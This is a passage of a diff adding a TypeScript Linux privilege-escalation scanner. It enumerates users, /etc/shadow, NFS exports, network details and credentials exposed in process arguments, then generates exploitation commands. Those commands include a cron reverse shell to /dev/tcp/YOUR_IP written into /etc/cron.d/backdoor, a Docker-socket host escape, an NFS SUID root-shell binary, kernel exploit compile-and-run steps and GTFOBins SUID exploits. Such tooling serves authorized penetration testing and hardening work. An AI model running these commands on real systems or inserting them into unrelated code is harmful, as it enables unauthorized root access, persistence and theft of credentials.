@@ -1,0 +1,749 @@
+     1→  2001→      'find / -user root -perm -o+w -type f 2>/dev/null | head -50'
+     2→  2002→    );
+     3→  2003→
+     4→  2004→    const files = worldWritableResult.output.split('\n').filter(f => f.trim());
+     5→  2005→
+     6→  2006→    // Categorize files by type
+     7→  2007→    const categorized: Record<string, string[]> = {
+     8→  2008→      config: [],
+     9→  2009→      script: [],
+    10→  2010→      library: [],
+    11→  2011→      web: [],
+    12→  2012→      other: []
+    13→  2013→    };
+    14→  2014→
+    15→  2015→    for (const file of files) {
+    16→  2016→      if (file.match(/\.(conf|cfg|ini|json|xml|yaml|yml|properties)$/)) categorized.config.push(file);
+    17→  2017→      else if (file.match(/\.(sh|py|pl|rb|php|js|bash)$/)) categorized.script.push(file);
+    18→  2018→      else if (file.match(/\.(so|dylib|a|la)$/)) categorized.library.push(file);
+    19→  2019→      else if (file.match(/(html|htm|php|asp|aspx|jsp)$/)) categorized.web.push(file);
+    20→  2020→      else categorized.other.push(file);
+    21→  2021→    }
+    22→  2022→
+    23→  2023→    const riskScore = files.length > 20 ? 90 : (files.length > 10 ? 70 : (files.length > 0 ? 50 : 0));
+    24→  2024→
+    25→  2025→    checks.push({
+    26→  2026→      id: 'world-writable-root',
+    27→  2027→      name: 'World-Writable Files Owned by Root (Real)',
+    28→  2028→      description: 'Real world-writable file discovery using find command',
+    29→  2029→      severity: files.length > 20 ? 'critical' : (files.length > 10 ? 'high' : (files.length > 0 ? 'medium' : 'info')),
+    30→  2030→      category: 'permissions',
+    31→  2031→      command: 'find / -user root -perm -o+w -type f 2>/dev/null | head -50',
+    32→  2032→      result: files.join('\n') || 'None found',
+    33→  2033→      found: files.length > 0,
+    34→  2034→      details: {
+    35→  2035→        files,
+    36→  2036→        count: files.length,
+    37→  2037→        categorized,
+    38→  2038→        topRiskFiles: categorized.config.concat(categorized.script).slice(0, 10)
+    39→  2039→      },
+    40→  2040→      remediation: 'Remove world-write permission: chmod o-w <file>. Investigate why these files are world-writable.',
+    41→  2041→      references: ['https://linux.die.net/man/1/find'],
+    42→  2042→      riskScore,
+    43→  2043→      executionTimeMs: worldWritableResult.executionTimeMs
+    44→  2044→    });
+    45→  2045→
+    46→  2046→    return checks;
+    47→  2047→  }
+    48→  2048→
+    49→  2049→  /**
+    50→  2050→   * Collects network information using REAL network commands
+    51→  2051→   */
+    52→  2052→  private checkNetworkInfo(): PrivilegeEscalationCheck[] {
+    53→  2053→    const checks: PrivilegeEscalationCheck[] = [];
+    54→  2054→
+    55→  2055→    // Get REAL network information
+    56→  2056→    const interfaces = this.execCommand('ip addr show 2>/dev/null || ifconfig 2>/dev/null');
+    57→  2057→    const routes = this.execCommand('ip route 2>/dev/null || route -n 2>/dev/null');
+    58→  2058→    const arp = this.execCommand('arp -a 2>/dev/null');
+    59→  2059→    const dns = this.execCommand('cat /etc/resolv.conf 2>/dev/null');
+    60→  2060→    const hosts = this.execCommand('cat /etc/hosts 2>/dev/null');
+    61→  2061→    
+    62→  2062→    // Check for promiscuous mode
+    63→  2063→    const promiscuous = this.execCommand('ip link show 2>/dev/null | grep PROMISC');
+    64→  2064→    
+    65→  2065→    // Get listening connections
+    66→  2066→    const connections = this.execCommand('ss -tulpen 2>/dev/null || netstat -tulpen 2>/dev/null');
+    67→  2067→
+    68→  2068→    // Extract internal IP ranges
+    69→  2069→    const internalIPs = (interfaces.output.match(/\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}/g) || [])
+    70→  2070→      .filter(ip => ip.startsWith('192.168.') || ip.startsWith('10.') || 
+    71→  2071→                     (ip.startsWith('172.') && parseInt(ip.split('.')[1]) >= 16 && parseInt(ip.split('.')[1]) <= 31));
+    72→  2072→
+    73→  2073→    const riskScore = promiscuous.output.length > 0 ? 70 : (internalIPs.length > 5 ? 40 : 10);
+    74→  2074→
+    75→  2075→    checks.push({
+    76→  2076→      id: 'network-information',
+    77→  2077→      name: 'Network Information Gathering (Real)',
+    78→  2078→      description: 'Real network configuration gathering using ip/ifconfig/ss commands',
+    79→  2079→      severity: promiscuous.output.length > 0 ? 'high' : 'info',
+    80→  2080→      category: 'network',
+    81→  2081→      command: 'ip addr show; ip route; arp -a; cat /etc/resolv.conf; ss -tulpen',
+    82→  2082→      result: `Interfaces found: ${(interfaces.output.match(/^\d+: /gm) || []).length}\nPromiscuous mode: ${promiscuous.output.length > 0 ? 'YES' : 'NO'}\nInternal IPs: ${internalIPs.length}`,
+    83→  2083→      found: true,
+    84→  2084→      details: {
+    85→  2085→        interfaces: interfaces.output.substring(0, 2000),
+    86→  2086→        routes: routes.output.substring(0, 1000),
+    87→  2087→        arpTable: arp.output.substring(0, 500),
+    88→  2088→        dnsConfig: dns.output,
+    89→  2089→        hostsFile: hosts.output.substring(0, 500),
+    90→  2090→        promiscuousMode: promiscuous.output.length > 0,
+    91→  2091→        promiscuousDetails: promiscuous.output,
+    92→  2092→        listeningConnections: connections.output.substring(0, 1500),
+    93→  2093→        internalIPs
+    94→  2094→      },
+    95→  2095→      references: ['https://book.hacktricks.xyz/pentesting-network-information-gathering'],
+    96→  2096→      riskScore,
+    97→  2097→      executionTimeMs: interfaces.executionTimeMs + routes.executionTimeMs
+    98→  2098→    });
+    99→  2099→
+   100→  2100→    return checks;
+   101→  2101→  }
+   102→  2102→
+   103→  2103→  /**
+   104→  2104→   * Enumerates user information using REAL system commands
+   105→  2105→   */
+   106→  2106→  private checkUserInformation(): PrivilegeEscalationCheck[] {
+   107→  2107→    const checks: PrivilegeEscalationCheck[] = [];
+   108→  2108→
+   109→  2109→    // Get REAL user information
+   110→  2110→    const whoami = this.execCommand('whoami');
+   111→  2111→    const id = this.execCommand('id');
+   112→  2112→    const groups = this.execCommand('groups');
+   113→  2113→    const users = this.execCommand('cat /etc/passwd');
+   114→  2114→    
+   115→  2115→    // Check for empty password users using REAL awk command
+   116→  2116→    const emptyPasswords = this.execCommand(
+   117→  2117→      'awk -F: \'($2 == "") {print $1": uid="$3}\' /etc/shadow 2>/dev/null || echo "Cannot read /etc/shadow"'
+   118→  2118→    );
+   119→  2119→    
+   120→  2120→    // Check for UID 0 users
+   121→  2121→    const uidZeroUsers = this.execCommand("awk -F: '($3 == 0) {print $1}' /etc/passwd");
+   122→  2122→    
+   123→  2123→    // Check for users with login shells
+   124→  2124→    const shellUsers = this.execCommand("grep -v '\\(nologin\\|false\\)$' /etc/passwd | awk -F: '{print $1\" shell=\"$7}'");
+   125→  2125→    
+   126→  2126→    // Check password policy
+   127→  2127→    const passwordPolicy = this.execCommand('cat /etc/pam.d/common-password 2>/dev/null | grep -E "(pam_cracklib|pam_pwquality|minlen|difok)"');
+   128→  2128→    
+   129→  2129→    // Check for password aging
+   130→  2130→    const passwordAging = this.execCommand('cat /etc/login.defs 2>/dev/null | grep -E "(PASS_MAX_DAYS|PASS_MIN_DAYS|PASS_WARN_AGE)"');
+   131→  2131→
+   132→  2132→    const emptyPwdUsers = emptyPasswords.output.split('\n').filter(u => u && u !== 'Cannot read /etc/shadow');
+   133→  2133→    const uid0Users = uidZeroUsers.output.split('\n').filter(u => u);
+   134→  2134→
+   135→  2135→    const riskScore = emptyPwdUsers.includes('root') ? 100 : (emptyPwdUsers.length > 0 ? 80 : (uid0Users.length > 1 ? 60 : 10));
+   136→  2136→
+   137→  2137→    checks.push({
+   138→  2138→      id: 'user-enumeration',
+   139→  2139→      name: 'User Information Enumeration (Real)',
+   140→  2140→      description: 'Real user enumeration using whoami, id, cat /etc/passwd, and /etc/shadow analysis',
+   141→  2141→      severity: emptyPwdUsers.includes('root') ? 'critical' : (emptyPwdUsers.length > 0 ? 'high' : 'info'),
+   142→  2142→      category: 'users',
+   143→  2143→      command: 'whoami; id; groups; cat /etc/passwd; awk -F: \'($2 == "") {print $1}\' /etc/shadow 2>/dev/null',
+   144→  2144→      result: `Current user: ${whoami.output}\nUID: ${id.output}\nGroups: ${groups.output}\nEmpty password users: ${emptyPwdUsers.length}\nUID 0 users: ${uid0Users.length}`,
+   145→  2145→      found: true,
+   146→  2146→      details: {
+   147→  2147→        currentUser: whoami.output,
+   148→  2148→        userIdentity: id.output,
+   149→  2149→        groups: groups.output,
+   150→  2150→        emptyPasswordUsers: emptyPwdUsers,
+   151→  2151→        uidZeroUsers: uid0Users,
+   152→  2152→        usersWithShells: shellUsers.output.split('\n').filter(u => u).slice(0, 20),
+   153→  2153→        passwordPolicy: passwordPolicy.output,
+   154→  2154→        passwordAging: passwordAging.output,
+   155→  2155→        totalUsers: users.output.split('\n').length
+   156→  2156→      },
+   157→  2157→      remediation: emptyPwdUsers.length > 0 
+   158→  2158→        ? 'CRITICAL: Users with empty passwords detected! Lock accounts immediately: passwd -l <user>'
+   159→  2159→        : 'Implement strong password policies. Remove unused accounts. Limit UID 0 to root only.',
+   160→  2160→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#users'],
+   161→  2161→      riskScore,
+   162→  2162→      executionTimeMs: whoami.executionTimeMs + id.executionTimeMs
+   163→  2163→    });
+   164→  2164→
+   165→  2165→    return checks;
+   166→  2166→  }
+   167→  2167→
+   168→  2168→  /**
+   169→  2169→   * Checks for NFS exports with no_root_squash using REAL commands
+   170→  2170→   */
+   171→  2171→  private checkNFSExports(): PrivilegeEscalationCheck[] {
+   172→  2172→    const checks: PrivilegeEscalationCheck[] = [];
+   173→  2173→
+   174→  2174→    // Check for NFS exports using REAL commands
+   175→  2175→    const exports = this.execCommand('cat /etc/exports 2>/dev/null');
+   176→  2176→    const nfsMounted = this.execCommand('mount | grep nfs 2>/dev/null');
+   177→  2177→    const nfs4Mounted = this.execCommand('mount | grep nfs4 2>/dev/null');
+   178→  2178→
+   179→  2179→    // Check for no_root_squash
+   180→  2180→    const noRootSquash = /no_root_squash|no_root_squash_all/.test(exports.output);
+   181→  2181→    const insecure = /insecure|no_secure/.test(exports.output);
+   182→  2182→    const rwExport = /rw/.test(exports.output);
+   183→  2183→
+   184→  2184→    // Check mounted NFS shares for write access
+   185→  2185→    const writableNFS: string[] = [];
+   186→  2186→    if (nfsMounted.output || nfs4Mounted.output) {
+   187→  2187→      const nfsShares = (nfsMounted.output + '\n' + nfs4Mounted.output).split('\n').filter(l => l);
+   188→  2188→      for (const share of nfsShares.slice(0, 5)) {
+   189→  2189→        const mountPoint = share.split(' ')[2];
+   190→  2190→        if (mountPoint) {
+   191→  2191→          const writeCheck = this.execCommand(`test -w "${mountPoint}" 2>/dev/null && echo "WRITABLE"`).output;
+   192→  2192→          if (writeCheck === 'WRITABLE') {
+   193→  2193→            writableNFS.push(mountPoint);
+   194→  2194→          }
+   195→  2195→        }
+   196→  2196→      }
+   197→  2197→    }
+   198→  2198→
+   199→  2199→    const riskScore = (noRootSquash && writableNFS.length > 0) ? 95 : (noRootSquash ? 80 : (writableNFS.length > 0 ? 60 : 0));
+   200→  2200→
+   201→  2201→    checks.push({
+   202→  2202→      id: 'nfs-exports',
+   203→  2203→      name: 'NFS Export Analysis (Real)',
+   204→  2204→      description: 'Real NFS export and mount analysis for no_root_squash detection',
+   205→  2205→      severity: (noRootSquash && writableNFS.length > 0) ? 'critical' : (noRootSquash ? 'high' : (writableNFS.length > 0 ? 'medium' : 'info')),
+   206→  2206→      category: 'nfs',
+   207→  2207→      command: 'cat /etc/exports 2>/dev/null; mount | grep nfs',
+   208→  2208→      result: `no_root_squash: ${noRootSquash}, Writable NFS mounts: ${writableNFS.length}`,
+   209→  2209→      found: noRootSquash || writableNFS.length > 0,
+   210→  2210→      details: {
+   211→  2211→        exportsContent: exports.output,
+   212→  2212→        nfsMounted: nfsMounted.output,
+   213→  2213→        nfs4Mounted: nfs4Mounted.output,
+   214→  2214→        noRootSquash,
+   215→  2215→        insecure,
+   216→  2216→        rwExport,
+   217→  2217→        writableNFS,
+   218→  2218→        exploitationVector: noRootSquash 
+   219→  2219→          ? 'Create SUID binary on NFS share, execute on local machine for root'
+   220→  2220→          : writableNFS.length > 0 
+   221→  2221→            ? 'May be able to modify files on NFS share'
+   222→  2222→            : 'No immediate exploitation vector'
+   223→  2223→      },
+   224→  2224→      remediation: noRootSquash 
+   225→  2225→        ? 'CRITICAL: Remove no_root_squash from /etc/exports! This allows root access via NFS.'
+   226→  2226→        : 'Review NFS exports. Use root_squash, secure ports, and restrict access.',
+   227→  2227→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#nfs'],
+   228→  2228→      riskScore,
+   229→  2229→      executionTimeMs: exports.executionTimeMs
+   230→  2230→    });
+   231→  2231→
+   232→  2232→    return checks;
+   233→  2233→  }
+   234→  2234→
+   235→  2235→  /**
+   236→  2236→   * Checks password policies using REAL commands
+   237→  2237→   */
+   238→  2238→  private checkPasswordPolicy(): PrivilegeEscalationCheck[] {
+   239→  2239→    const checks: PrivilegeEscalationCheck[] = [];
+   240→  2240→
+   241→  2241→    // Get password policy using REAL commands
+   242→  2242→    const pamCracklib = this.execCommand('grep -E "(minlen|difok|ucredit|lcredit|dcredit|ocredit|maxrepeat|reject_user)" /etc/pam.d/common-password 2>/dev/null || grep -r "pam_cracklib\\|pam_pwquality" /etc/pam.d/ 2>/dev/null');
+   243→  2243→    const loginDefs = this.execCommand('cat /etc/login.defs 2>/dev/null | grep -E "(PASS_|ENCRYPT_METHOD)"');
+   244→  2244→    const pwQualityConf = this.execCommand('cat /etc/security/pwquality.conf 2>/dev/null');
+   245→  2245→    
+   246→  2246→    // Check for weak password hashes
+   247→  2247→    const hashMethod = this.execCommand('grep "^ENCRYPT_METHOD" /etc/login.defs 2>/dev/null || echo "MD5/DES may be used"');
+   248→  2248→    const weakHash = /md5|des|crypt$/.test(hashMethod.output.toLowerCase());
+   249→  2249→
+   250→  2250→    // Check minimum password length
+   251→  2251→    const minLengthMatch = pamCracklib.output.match(/minlen=(\d+)/);
+   252→  2252→    const minLength = minLengthMatch ? parseInt(minLengthMatch[1], 10) : 0;
+   253→  2253→
+   254→  2254→    const issues: string[] = [];
+   255→  2255→    if (weakHash) issues.push('Weak hashing algorithm (MD5/DES)');
+   256→  2256→    if (minLength < 8) issues.push(`Minimum password length too short (${minLength})`);
+   257→  2257→    if (!pamCracklib.output) issues.push('No password quality enforcement configured');
+   258→  2258→    if (!loginDefs.output) issues.push('No login.defs password aging configured');
+   259→  2259→
+   260→  2260→    const riskScore = weakHash ? 70 : (issues.length > 2 ? 60 : (issues.length > 0 ? 40 : 10));
+   261→  2261→
+   262→  2262→    checks.push({
+   263→  2263→      id: 'password-policy',
+   264→  2264→      name: 'Password Policy Analysis (Real)',
+   265→  2265→      description: 'Real password policy audit using PAM and login.defs analysis',
+   266→  2266→      severity: weakHash ? 'high' : (issues.length > 2 ? 'medium' : (issues.length > 0 ? 'low' : 'info')),
+   267→  2267→      category: 'passwords',
+   268→  2268→      command: 'grep -E "(minlen|difok)" /etc/pam.d/common-password; cat /etc/login.defs | grep PASS_; cat /etc/security/pwquality.conf',
+   269→  2269→      result: `Issues found: ${issues.length}, Min length: ${minLength}, Weak hash: ${weakHash}`,
+   270→  2270→      found: issues.length > 0,
+   271→  2271→      details: {
+   272→  2272→        pamConfiguration: pamCracklib.output,
+   273→  2273→        loginDefs: loginDefs.output,
+   274→  2274→        pwQuality: pwQualityConf.output,
+   275→  2275→        hashMethod: hashMethod.output,
+   276→  2276→        issues,
+   277→  2277→        minLength,
+   278→  2278→        recommendations: [
+   279→  2279→          ...(minLength < 12 ? ['Set minlen >= 12'] : []),
+   280→  2280→          ...(weakHash ? ['Use SHA512 hashing'] : []),
+   281→  2281→          ...(!pamCracklib.output ? ['Configure pam_pwquality'] : [])
+   282→  2282→        ]
+   283→  2283→      },
+   284→  2284→      remediation: 'Configure strong password policies: minlen=12, difok=3, ucredit=-1 lcredit=-1 dcredit=-1 ocredit=-1. Use SHA512.',
+   285→  2285→      references: ['https://linux.die.net/man/5/pam_pwquality', 'https://linux.die.net/man/5/login.defs'],
+   286→  2286→      riskScore,
+   287→  2287→      executionTimeMs: pamCracklib.executionTimeMs
+   288→  2288→    });
+   289→  2289→
+   290→  2290→    return checks;
+   291→  2291→  }
+   292→  2292→
+   293→  2293→  /**
+   294→  2294→   * Inspects running processes for credentials using REAL ps command
+   295→  2295→   */
+   296→  2296→  private checkProcessCredentials(): PrivilegeEscalationCheck[] {
+   297→  2297→    const checks: PrivilegeEscalationCheck[] = [];
+   298→  2298→
+   299→  2299→    // Get running processes with arguments using REAL ps command
+   300→  2300→    const processes = this.execCommand('ps auxww 2>/dev/null');
+   301→  2301→    
+   302→  2302→    // Look for processes with potential credentials in command line
+   303→  2303→    const credPatterns = [
+   304→  2304→      /password[=:]\S+/i,
+   305→  2305→      /passwd[=:]\S+/i,
+   306→  2306→      /token[=:]\S+/i,
+   307→  2307→      /secret[=:]\S+/i,
+   308→  2308→      /api.key[=:]\S+/i,
+   309→  2309→      /api_key[=:]\S+/i,
+   310→  2310→      /access.key[=:]\S+/i,
+   311→  2311→      /jdbc:.+/i,
+   312→  2312→      /mongodb:\/\/\S+:\S+@\S+/i,
+   313→  2313→      /postgres:\/\/\S+:\S+@\S+/i,
+   314→  2314→      /mysql:\/\/\S+:\S+@\S+/i,
+   315→  2315→      /redis:\/\/:\S+@\S+/i,
+   316→  2316→      /-p\s+[a-zA-Z0-9]{8,}/,
+   317→  2317→      /--password=\S+/i,
+   318→  2318→      /-D[A-Za-z]*\.password=\S+/i
+   319→  2319→    ];
+   320→  2320→
+   321→  2321→    const processesWithCreds: Array<{ pid: string; user: string; cmd: string; match: string }> = [];
+   322→  2322→    
+   323→  2323→    for (const line of processes.output.split('\n').slice(1)) { // Skip header
+   324→  2324→      for (const pattern of credPatterns) {
+   325→  2325→        const match = line.match(pattern);
+   326→  2326→        if (match) {
+   327→  2327→          const parts = line.trim().split(/\s+/);
+   328→  2328→          processesWithCreds.push({
+   329→  2329→            pid: parts[1],
+   330→  2330→            user: parts[0],
+   331→  2331→            cmd: line.trim().substring(0, 200),
+   332→  2332→            match: match[0]
+   333→  2333→          });
+   334→  2334→          break;
+   335→  2335→        }
+   336→  2336→      }
+   337→  2337→    }
+   338→  2338→
+   339→  2339→    // Check for interesting processes
+   340→  2340→    const interestingProcs = this.execCommand(
+   341→  2341→      'ps aux | grep -E "(vpn|openvpn|ssh.*-D|ncat|nc -l|socat|proxy|mitmproxy|burp|wireshark|tcpdump|strace|gdb)" | grep -v grep'
+   342→  2342→    );
+   343→  2343→
+   344→  2344→    const riskScore = processesWithCreds.length > 0 ? 85 : (interestingProcs.output.length > 0 ? 40 : 0);
+   345→  2345→
+   346→  2346→    checks.push({
+   347→  2347→      id: 'process-credentials',
+   348→  2348→      name: 'Process Credential Inspection (Real)',
+   349→  2349→      description: 'Real process inspection for credentials exposed in command line arguments',
+   350→  2350→      severity: processesWithCreds.length > 0 ? 'critical' : (interestingProcs.output.length > 0 ? 'medium' : 'info'),
+   351→  2351→      category: 'processes',
+   352→  2352→      command: 'ps auxww',
+   353→  2353→      result: `Found ${processesWithCreds.length} processes with potential credentials in cmdline`,
+   354→  2354→      found: processesWithCreds.length > 0 || interestingProcs.output.length > 0,
+   355→  2355→      details: {
+   356→  2356→        processesWithCredentials: processesWithCreds,
+   357→  2357→        interestingProcesses: interestingProcs.output.split('\n').filter(l => l).slice(0, 20),
+   358→  2358→        totalProcesses: processes.output.split('\n').length - 1
+   359→  2359→      },
+   360→  2360→      remediation: processesWithCreds.length > 0 
+   361→  2361→        ? 'CRITICAL: Credentials visible in process list! Pass credentials via stdin, files, or environment.'
+   362→  2362→        : 'Avoid passing credentials in command line arguments. Use secure credential passing mechanisms.',
+   363→  2363→      references: ['https://man7.org/linux/man-pages/man1/ps.1.html'],
+   364→  2364→      riskScore,
+   365→  2365→      executionTimeMs: processes.executionTimeMs
+   366→  2366→    });
+   367→  2367→
+   368→  2368→    return checks;
+   369→  2369→  }
+   370→  2370→
+   371→  2371→  // =========================================================================
+   372→  2372→  // Command Generation Methods
+   373→  2373→  // =========================================================================
+   374→  2374→
+   375→  2375→  /**
+   376→  2376→   * Generates exploitation commands based on scan results
+   377→  2377→   */
+   378→  2378→  private generateCommands(checks: PrivilegeEscalationCheck[]): GeneratedCommand[] {
+   379→  2379→    const commands: GeneratedCommand[] = [];
+   380→  2380→
+   381→  2381→    // Basic enumeration commands
+   382→  2382→    commands.push({
+   383→  2383→      id: 'enum-basic',
+   384→  2384→      name: 'Basic System Enumeration',
+   385→  2385→      description: 'Gather basic system information',
+   386→  2386→      command: 'uname -a; id; whoami; hostname; date; cat /etc/os-release',
+   387→  2387→      category: 'enumeration',
+   388→  2388→      riskLevel: 'safe',
+   389→  2389→      expectedOutcome: 'System information display'
+   390→  2390→    });
+   391→  2391→
+   392→  2392→    commands.push({
+   393→  2393→      id: 'enum-users',
+   394→  2394→      name: 'User Enumeration',
+   395→  2395→      description: 'List all users and their properties',
+   396→  2396→      command: 'cat /etc/passwd; awk -F: \'{print $1}\' /etc/passwd; cat /etc/group',
+   397→  2397→      category: 'enumeration',
+   398→  2398→      riskLevel: 'safe',
+   399→  2399→      expectedOutcome: 'List of users and groups'
+   400→  2400→    });
+   401→  2401→
+   402→  2402→    commands.push({
+   403→  2403→      id: 'enum-privileges',
+   404→  2404→      name: 'Privilege Enumeration',
+   405→  2405→      description: 'Check current user privileges',
+   406→  2406→      command: 'sudo -l; id; groups; cat /etc/sudoers 2>/dev/null',
+   407→  2407→      category: 'enumeration',
+   408→  2408→      riskLevel: 'safe',
+   409→  2409→      expectedOutcome: 'Display sudo rules and group memberships'
+   410→  2410→    });
+   411→  2411→
+   412→  2412→    // Generate SUID exploitation commands from GTFOBins
+   413→  2413→    const suidCheck = checks.find(c => c.id === 'suid-binaries');
+   414→  2414→    if (suidCheck?.found && suidCheck.details) {
+   415→  2415→      const details = suidCheck.details as { exploitable?: Array<{ binary: string; exploit: string; cve?: string }> };
+   416→  2416→      if (details.exploitable?.length) {
+   417→  2417→        for (const exp of details.exploitable.slice(0, 5)) {
+   418→  2418→          const gtfoEntry = GTFOBINS_DB[exp.binary];
+   419→  2419→          commands.push({
+   420→  2420→            id: `suid-${exp.binary.replace(/\//g, '-').replace(/^-/,'')}`,
+   421→  2421→            name: `Exploit SUID: ${exp.binary}`,
+   422→  2422→            description: `Attempt privilege escalation via ${exp.binary}${exp.cve ? ` (${exp.cve})` : ''}`,
+   423→  2423→            command: gtfoEntry?.suid[0] || exp.exploit,
+   424→  2424→            category: 'exploitation',
+   425→  2425→            riskLevel: 'dangerous',
+   426→  2426→            expectedOutcome: 'Root shell (-p preserves SUID)'
+   427→  2427→          });
+   428→  2428→        }
+   429→  2429→      }
+   430→  2430→    }
+   431→  2431→
+   432→  2432→    // Generate capability exploitation commands
+   433→  2433→    const capCheck = checks.find(c => c.id === 'linux-capabilities');
+   434→  2434→    if (capCheck?.found && capCheck.details) {
+   435→  2435→      const details = capCheck.details as { dangerousCapabilities?: Array<{ file: string; capabilities: string[]; exploitationVectors: Array<{ capability: string; exploitation: string; exploitCommand: string }> }> };
+   436→  2436→      if (details.dangerousCapabilities?.length) {
+   437→  2437→        for (const dc of details.dangerousCapabilities.slice(0, 3)) {
+   438→  2438→          for (const ev of dc.exploitationVectors.slice(0, 1)) {
+   439→  2439→            commands.push({
+   440→  2440→              id: `cap-${dc.file.replace(/\//g, '-')}-${ev.capability.toLowerCase()}`,
+   441→  2441→              name: `Exploit Capability: ${ev.capability} on ${dc.file}`,
+   442→  2442→              description: `Attempt privilege escalation via ${ev.capability}: ${ev.exploitation}`,
+   443→  2443→              command: ev.exploitCommand,
+   444→  2444→              category: 'exploitation',
+   445→  2445→              riskLevel: 'dangerous',
+   446→  2446→              expectedOutcome: 'Privilege escalation depending on capability'
+   447→  2447→            });
+   448→  2448→          }
+   449→  2449→        }
+   450→  2450→      }
+   451→  2451→    }
+   452→  2452→
+   453→  2453→    // Generate kernel exploit commands
+   454→  2454→    const kernelCheck = checks.find(c => c.id === 'kernel-version');
+   455→  2455→    if (kernelCheck?.found && kernelCheck.details) {
+   456→  2456→      const details = kernelCheck.details as { matchingExploits?: Array<{ name: string; sourceUrl: string; cve: string; severity: string }> };
+   457→  2457→      if (details.matchingExploits?.length) {
+   458→  2458→        for (const exploit of details.matchingExploits.slice(0, 3)) {
+   459→  2459→          commands.push({
+   460→  2460→            id: `kernel-${exploit.name.replace(/\s+/g, '-').toLowerCase()}`,
+   461→  2461→            name: `Kernel Exploit: ${exploit.name}`,
+   462→  2462→            description: `Compile and run ${exploit.name} (${exploit.cve}) for privilege escalation`,
+   463→  2463→            command: `# Download from: ${exploit.sourceUrl}\ngcc exploit.c -o exploit && ./exploit\n# Or search: searchsploit ${exploit.cve}`,
+   464→  2464→            category: 'exploitation',
+   465→  2465→            riskLevel: 'dangerous',
+   466→  2466→            expectedOutcome: 'Root shell if exploit succeeds'
+   467→  2467→          });
+   468→  2468→        }
+   469→  2469→      }
+   470→  2470→    }
+   471→  2471→
+   472→  2472→    // Docker escape commands
+   473→  2473→    const dockerCheck = checks.find(c => c.id === 'docker-security');
+   474→  2474→    if (dockerCheck?.found) {
+   475→  2475→      const details = dockerCheck.details as { dockerSocketAccessible?: boolean; inContainer?: boolean };
+   476→  2476→      
+   477→  2477→      if (details.dockerSocketAccessible) {
+   478→  2478→        commands.push({
+   479→  2479→          id: 'docker-socket-escape',
+   480→  2480→          name: 'Docker Socket Escape',
+   481→  2481→          description: 'Escape to host via Docker socket access',
+   482→  2482→          command: 'docker run -v /:/host --rm -it alpine chroot /host /bin/sh',
+   483→  2483→          category: 'container-escape',
+   484→  2484→          riskLevel: 'dangerous',
+   485→  2485→          expectedOutcome: 'Root shell on host'
+   486→  2486→        });
+   487→  2487→      }
+   488→  2488→      
+   489→  2489→      if (details.inContainer) {
+   490→  2490→        commands.push({
+   491→  2491→          id: 'docker-namespace-escape',
+   492→  2492→          name: 'Namespace Escape Attempt',
+   493→  2493→          description: 'Try various container escape techniques',
+   494→  2494→          command: `# Check for capabilities\ncapsh --print\n# If CAP_SYS_ADMIN:\nunshare -r /bin/bash\n# If mounted docker.socket:\ndocker run -v /:/host alpine chroot /host /bin/sh`,
+   495→  2495→          category: 'container-escape',
+   496→  2496→          riskLevel: 'dangerous',
+   497→  2497→          expectedOutcome: 'Potential root on host'
+   498→  2498→        });
+   499→  2499→      }
+   500→  2500→    }
+   501→  2501→
+   502→  2502→    // Cron exploitation commands
+   503→  2503→    const cronCheck = checks.find(c => c.id === 'cron-jobs-analysis');
+   504→  2504→    if (cronCheck?.found && cronCheck.details) {
+   505→  2505→      const details = cronCheck.details as { writableLocations?: string[] };
+   506→  2506→      if (details.writableLocations?.length) {
+   507→  2507→        commands.push({
+   508→  2508→          id: 'cron-reverse-shell',
+   509→  2509→          name: 'Cron Reverse Shell',
+   510→  2510→          description: 'Add reverse shell to writable cron location',
+   511→  2511→          command: `echo "* * * * * /bin/bash -i >& /dev/tcp/YOUR_IP/4444 0>&1" > /etc/cron.d/backdoor\n# Or for writable script:\necho "#!/bin/bash\n/bin/bash -i >& /dev/tcp/YOUR_IP/4444 0>&1" > /path/to/writable/script.sh`,
+   512→  2512→          category: 'exploitation',
+   513→  2513→          riskLevel: 'dangerous',
+   514→  2514→          expectedOutcome: 'Reverse shell when cron executes'
+   515→  2515→        });
+   516→  2516→      }
+   517→  2517→    }
+   518→  2518→
+   519→  2519→    // NFS exploitation commands
+   520→  2520→    const nfsCheck = checks.find(c => c.id === 'nfs-exports');
+   521→  2521→    if (nfsCheck?.found && nfsCheck.details) {
+   522→  2522→      const details = nfsCheck.details as { noRootSquash?: boolean; writableNFS?: string[] };
+   523→  2523→      if (details.noRootSquash && details.writableNFS?.length) {
+   524→  2524→        commands.push({
+   525→  2525→          id: 'nfs-privesc',
+   526→  2526→          name: 'NFS Privilege Escalation',
+   527→  2527→          description: 'Exploit no_root_squash NFS mount for root',
+   528→  2528→          command: `# On attacking machine:\necho 'int main() { setgid(0); setuid(0); system("/bin/bash"); }' > /tmp/exploit.c\ngcc /tmp/exploit.c -o /tmp/exploit\nchmod +s /tmp/exploit\n# Copy to NFS share:\ncp /tmp/exploit ${details.writableNFS[0]}/\n# On target:\n${details.writableNFS[0]}/exploit`,
+   529→  2529→          category: 'exploitation',
+   530→  2530→          riskLevel: 'dangerous',
+   531→  2531→          expectedOutcome: 'Root shell via SUID binary on NFS'
+   532→  2532→        });
+   533→  2533→      }
+   534→  2534→    }
+   535→  2535→
+   536→  2536→    // General useful commands
+   537→  2537→    commands.push({
+   538→  2538→      id: 'find-passwords',
+   539→  2539→      name: 'Search for Password Files',
+   540→  2540→      description: 'Search common locations for password files',
+   541→  2541→      command: 'find / -name "*.conf" -o -name "*.cfg" -o -name "*.ini" -o -name "*password*" -o -name "*credential*" 2>/dev/null | head -20',
+   542→  2542→      category: 'information-gathering',
+   543→  2543→      riskLevel: 'safe',
+   544→  2544→      expectedOutcome: 'List of potential password files'
+   545→  2545→    });
+   546→  2546→
+   547→  2547→    commands.push({
+   548→  2548→      id: 'check-network',
+   549→  2549→      name: 'Network Reconnaissance',
+   550→  2550→      description: 'Gather network information for lateral movement',
+   551→  2551→      command: 'ip addr; ip route; arp -a; ss -tlnp; netstat -antp 2>/dev/null',
+   552→  2552→      category: 'reconnaissance',
+   553→  2553→      riskLevel: 'safe',
+   554→  2554→      expectedOutcome: 'Network configuration details'
+   555→  2555→    });
+   556→  2556→
+   557→  2557→    commands.push({
+   558→  2558→      id: 'check-running-procs',
+   559→  2559→      name: 'Process Enumeration',
+   560→  2560→      description: 'List running processes and identify interesting ones',
+   561→  2561→      command: 'ps auxf; top -bn1 | head -20',
+   562→  2562→      category: 'enumeration',
+   563→  2563→      riskLevel: 'safe',
